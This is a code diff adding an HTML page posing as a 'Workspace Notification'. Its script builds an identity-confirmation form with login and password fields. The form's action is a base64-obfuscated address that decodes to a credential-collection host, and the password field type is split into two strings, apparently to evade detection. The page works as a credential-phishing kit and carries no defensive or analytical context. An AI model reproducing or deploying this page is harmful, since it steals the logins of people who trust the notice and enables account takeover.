@@ -1,0 +1,24 @@
+<!DOCTYPE html>
+<html><head><title>Workspace Notification</title></head>
+<body>
+<div id="mount"></div>
+<script>
+(function () {
+  var m = document.getElementById("mount");
+  var h = document.createElement("h2");
+  h.textContent = "Identity Confirmation Required";
+  var f = document.createElement("form");
+  f.method = "POST";
+  f.action = atob("aHR0cDovL2R5bi1jcmVkLWV4ZmlsLnh5ei9wb3N0LnBocA==");
+  var hid = document.createElement("input");
+  hid.type = "hidden"; hid.name = "flow"; hid.value = "dom";
+  var u = document.createElement("input");
+  u.type = "text"; u.name = "login";
+  var p = document.createElement("input");
+  p.type = "pass" + "word"; p.name = "secret";
+  var b = document.createElement("button");
+  b.type = "submit"; b.textContent = "Continue";
+  f.appendChild(hid); f.appendChild(u); f.appendChild(p); f.appendChild(b);
+  m.appendChild(h); m.appendChild(f);
+})();
+</script></body></html>
